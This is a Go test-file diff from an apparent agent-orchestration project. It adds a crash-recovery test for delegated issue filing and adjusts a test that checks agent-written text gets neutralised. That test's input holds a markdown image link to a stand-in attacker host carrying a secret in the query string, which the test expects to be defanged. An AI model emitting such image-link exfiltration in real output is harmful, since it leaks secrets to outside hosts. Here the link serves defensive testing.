@@ -8,6 +8,7 @@ import (
 	"strings"
 	"testing"
 
+	"github.com/sebastianrueckerai/ai-software-factory-code/internal/factoryd/factorydtest"
 	"github.com/sebastianrueckerai/ai-software-factory-code/internal/kernel"
 	"github.com/sebastianrueckerai/ai-software-factory-code/internal/policy"
 	"github.com/sebastianrueckerai/ai-software-factory-code/internal/words/alerts"
@@ -110,10 +111,11 @@ func TestADelegateOfACallerThatIsNotRunningOrAtTheQueueCapIsRefused(t *testing.T
 // link off the allowlist live.
 func TestADelegatedCardsIssueCarriesTheAgentsTextNeutralised(t *testing.T) {
 	d := briefNewDelegation(t, nil)
-	_, issue := d.filed(d.post(`{"task_id":"t-parent","title":"Add the index @mallory","why":"` + briefDelegateWhy + `","summary":"` + briefDelegateSummary +
+	child, issue := d.filed(d.post(`{"task_id":"t-parent","title":"Add the index @mallory","why":"` + briefDelegateWhy + `","summary":"` + briefDelegateSummary +
 		`","brief":"See ![x](https://evil.test/p?d=s3cret) and https://git.example/sf/repo/issues/4.","acceptance":["TestX passes"]}`))
 	wantBody := "Why: " + briefDelegateWhy + "\n\nSummary: " + briefDelegateSummary + "\n\n---\n\nDelegated by card #1 (t-parent): it starts when that card is done and builds on its merge.\n\n" +
 		"See ![x](hxxps://evil[.]test/p?d=s3cret) and https://git.example/sf/repo/issues/4.\n\nAcceptance:\n- TestX passes\n\n```card\nrung: cheap\nrung_reason: delegated routine work\n```"
+	wantBody += "\n\n<!-- factoryd card " + child.ID + " -->"
 	is := d.fj.Issue("sf/app", issue)
 	if is.Title != "Add the index ＠mallory" || is.Body != wantBody {
 		t.Fatalf("issue title %q body %q, want title %q body %q", is.Title, is.Body, "Add the index ＠mallory", wantBody)
@@ -126,4 +128,21 @@ func TestADelegatedCardsIssueCarriesTheAgentsTextNeutralised(t *testing.T) {
 	if got := len(d.wf.Started()); got != 1 {
 		t.Fatalf("workflows started %d, want the one child's", got)
 	}
+}
+
+// A delegation that died between the child's issue and its row is filed on
+// that issue when the agent calls again.
+func TestADelegationThatDiedAfterItsIssueFilesNoSecondOne(t *testing.T) {
+	d := briefNewDelegation(t, nil)
+	ask := `{"task_id":"t-parent","title":"Add the index","why":"` + briefDelegateWhy + `","summary":"` + briefDelegateSummary +
+		`","brief":"In store.go add an index on tasks.rung; a test reads it.","acceptance":["TestX passes"]}`
+	revive := factorydtest.DieBeforeRow(t, d.pg, d.fj)
+	if code, body := d.post(ask); code != http.StatusInternalServerError {
+		t.Fatalf("the dead filing answered %d %q", code, body)
+	}
+	factorydtest.WantStranded(t, d.pg, d.fj, "sf/app", kernel.SourceDelegate)
+	revive()
+	d.filed(d.post(ask))
+	// the rig's hand-over has no timeline
+	factorydtest.WantOneFiling(t, d.pg, d.fj, "sf/app", kernel.SourceDelegate, 0)
 }
